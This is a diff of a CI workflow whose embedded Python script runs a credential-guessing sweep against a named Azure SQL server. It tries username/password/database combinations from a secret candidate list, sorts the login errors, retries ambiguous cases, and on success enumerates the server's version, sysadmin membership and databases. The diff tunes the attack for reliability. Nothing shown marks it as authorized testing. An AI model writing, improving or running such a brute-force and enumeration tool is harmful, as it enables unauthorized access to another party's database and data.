@@ -21,95 +21,82 @@ jobs:
           CANDS: ${{ secrets.SWEEP_CANDS }}
         run: |
           python3 - <<'PY'
-          import os, json, time, sys
-          from concurrent.futures import ThreadPoolExecutor, as_completed
+          import os, json, re, time, sys
+          from concurrent.futures import ThreadPoolExecutor
           import pymssql
-          SERVER = 'oroplay.database.windows.net'; PORT = 1433
-          PLAN = json.loads(os.environ['CANDS'])
-          print('TOTAL_PLAN=%d' % len(PLAN), flush=True)
+          SERVER='oroplay.database.windows.net'; PORT=1433
+          PLAN=json.loads(os.environ['CANDS'])
+          print('TOTAL_PLAN=%d'%len(PLAN), flush=True)
+
+          def code(e):
+              a=getattr(e,'args',None)
+              if a and isinstance(a[0], int): return a[0]
+              if a and isinstance(a[0], tuple) and a[0] and isinstance(a[0][0], int): return a[0][0]
+              m=re.search(r'\((\d{4,5}),', str(e))
+              return int(m.group(1)) if m else None
 
           def classify(e):
-              s = repr(e) + ' ' + str(e)
-              no = getattr(e, 'number', None)
-              if no == 18456 or '18456' in s or 'Login failed' in s:
-                  return 'LOGIN_FAILED_18456'
-              if '40615' in s:
-                  return 'FIREWALL_40615'
-              if '40532' in s:
-                  return 'CANNOT_OPEN_40532'
-              if '4060' in s or '911' in s:
-                  return 'CANNOT_OPEN_DB'
-              if '40613' in s:
-                  return 'DB_UNAVAILABLE_40613'
-              low = s.lower()
-              if 'timeout' in low or 'timed out' in low:
-                  return 'TIMEOUT'
-              return 'OTHER:' + s.replace('\n', ' ')[:140]
+              c=code(e); s=str(e)
+              if c==18456 or 'Login failed for user' in s: return 'LOGIN_FAILED_18456'
+              if c==40532: return 'CANNOT_OPEN_40532'
+              if c==40615 or '40615' in s: return 'FIREWALL_40615'
+              if c==40613 or '40613' in s: return 'DB_UNAVAILABLE_40613'
+              if c in (4060,911) or '4060' in s: return 'CANNOT_OPEN_DB'
+              low=s.lower()
+              if 'timeout' in low or 'timed out' in low: return 'TIMEOUT'
+              return 'OTHER:'+s.replace('\n',' ')[:120]
 
           def attempt(t):
-              u, pw, db = t
-              t0 = time.time()
+              u,pw,db=t; t0=time.time()
               try:
-                  c = pymssql.connect(server=SERVER, port=PORT, user=u, password=pw,
-                                      database=db, login_timeout=18, timeout=18)
-                  return (t, 'LOGIN_SUCCESS', round(time.time() - t0, 1), c)
+                  c=pymssql.connect(server=SERVER,port=PORT,user=u,password=pw,database=db,login_timeout=20,timeout=20)
+                  return (t,'LOGIN_SUCCESS',round(time.time()-t0,1),c)
               except Exception as e:
-                  return (t, classify(e), round(time.time() - t0, 1), None)
+                  return (t,classify(e),round(time.time()-t0,1),None)
 
           def enum(c):
-              out = {}
-              cur = c.cursor()
-              def q(s):
-                  cur.execute(s); return cur.fetchall()
-              for k, s in [('version', 'SELECT @@VERSION'),
-                           ('sysadmin', "SELECT IS_SRVROLEMEMBER('sysadmin')"),
-                           ('suser', 'SELECT SUSER_SNAME(),@@SERVERNAME,DB_NAME()')]:
-                  try: out[k] = str(q(s))
-                  except Exception as e: out[k+'_err'] = repr(e)[:160]
-              try: out['databases'] = [str(r[0]) for r in q('SELECT name FROM sys.databases')]
-              except Exception as e: out['databases_err'] = repr(e)[:160]
-              for db in ('oroplay', 'oroplay_new'):
+              out={}; cur=c.cursor()
+              def q(s): cur.execute(s); return cur.fetchall()
+              for k,s in [('version','SELECT @@VERSION'),('sysadmin',"SELECT IS_SRVROLEMEMBER('sysadmin')"),('suser','SELECT SUSER_SNAME(),@@SERVERNAME,DB_NAME()')]:
+                  try: out[k]=str(q(s))
+                  except Exception as e: out[k+'_err']=repr(e)[:160]
+              try: out['databases']=[str(r[0]) for r in q('SELECT name FROM sys.databases')]
+              except Exception as e: out['databases_err']=repr(e)[:160]
+              for db in ('oroplay','oroplay_new'):
                   try:
-                      cur.execute("SELECT COUNT(*) FROM [%s].sys.tables" % db)
-                      out['tables_'+db] = str(cur.fetchall())
-                  except Exception as e: out['tables_'+db+'_err'] = repr(e)[:160]
+                      cur.execute("SELECT COUNT(*) FROM [%s].sys.tables"%db); out['tables_'+db]=str(cur.fetchall())
+                  except Exception as e: out['tables_'+db+'_err']=repr(e)[:160]
               return out
 
-          pre = attempt(('__nonexistent__', 'x', 'master'))
-          print('PREFLIGHT CLASS=%s TIME=%.1f' % (pre[1].split(':')[0], pre[2]), flush=True)
-          if pre[1].startswith('OTHER'):
-              print('PREFLIGHT_DETAIL %s' % pre[1], flush=True)
+          pre=attempt(('__nonexistent__','x','master'))
+          print('PREFLIGHT CLASS=%s TIME=%.1f'%(pre[1].split(':')[0],pre[2]), flush=True)
 
-          ex = ThreadPoolExecutor(max_workers=10)
-          futs = {ex.submit(attempt, t): t for t in PLAN}
-          deadline = time.time() + 45*60
-          found = None; done = 0
-          for f in as_completed(futs):
-              if time.time() > deadline:
-                  print('DEADLINE_REACHED done=%d' % done, flush=True); break
-              try:
-                  res = f.result()
-              except Exception as e:
-                  print('FUTURE_ERR %r' % e, flush=True); continue
-              done += 1
-              u, pw, db = res[0]; cl = res[1]; dt = res[2]
-              print('RESULT LOGIN=%s DB=%s CLASS=%s TIME=%.1f' % (u, db, cl.split(':')[0], dt), flush=True)
-              if cl.startswith('OTHER'):
-                  print('  DETAIL %s' % cl, flush=True)
-              if done % 100 == 0:
-                  print('PROGRESS done=%d' % done, flush=True)
+          found=None; ambiguous=[]
+          ex=ThreadPoolExecutor(max_workers=3)
+          deadline=time.time()+45*60
+          futs=list(ex.map(attempt,PLAN))
+          for idx,res in enumerate(futs):
+              u,pw,db=res[0]; cl=res[1]
+              if time.time()>deadline: print('DEADLINE_AT=%d'%idx,flush=True); break
+              print('RESULT LOGIN=%s DB=%s CLASS=%s TIME=%.1f'%(u,db,cl.split(':')[0],res[2]), flush=True)
+              if cl.split(':')[0] not in ('LOGIN_FAILED_18456','LOGIN_SUCCESS'):
+                  ambiguous.append(res[0])
               if res[3] is not None:
-                  found = res
-                  for x in futs: x.cancel()
-                  break
+                  found=res; break
+          print('MAIN_PASS_DONE ambiguous=%d'%len(ambiguous), flush=True)
+          # sequential retry of any 40532/timeout/other to disambiguate
+          if found is None:
+              for t in ambiguous:
+                  res=attempt(t); u,pw,db=res[0]; cl=res[1]
+                  print('RETRY LOGIN=%s DB=%s CLASS=%s'%(u,db,cl.split(':')[0]), flush=True)
+                  if res[3] is not None:
+                      found=res; break
           if found:
-              u, pw, db = found[0]
-              print('WORKING LOGIN=%s DB=%s' % (u, db), flush=True)
-              try:
-                  print('ENUM ' + json.dumps(enum(found[3]), default=str)[:3000], flush=True)
-              except Exception as e:
-                  print('ENUM_ERR ' + repr(e)[:200], flush=True)
+              u,pw,db=found[0]
+              print('WORKING LOGIN=%s DB=%s'%(u,db), flush=True)
+              try: print('ENUM '+json.dumps(enum(found[3]),default=str)[:3000], flush=True)
+              except Exception as e: print('ENUM_ERR '+repr(e)[:200], flush=True)
               print('STOP_SUCCESS', flush=True)
           else:
-              print('DONE_NO_SUCCESS attempted=%d' % done, flush=True)
+              print('DONE_NO_SUCCESS', flush=True)
           PY
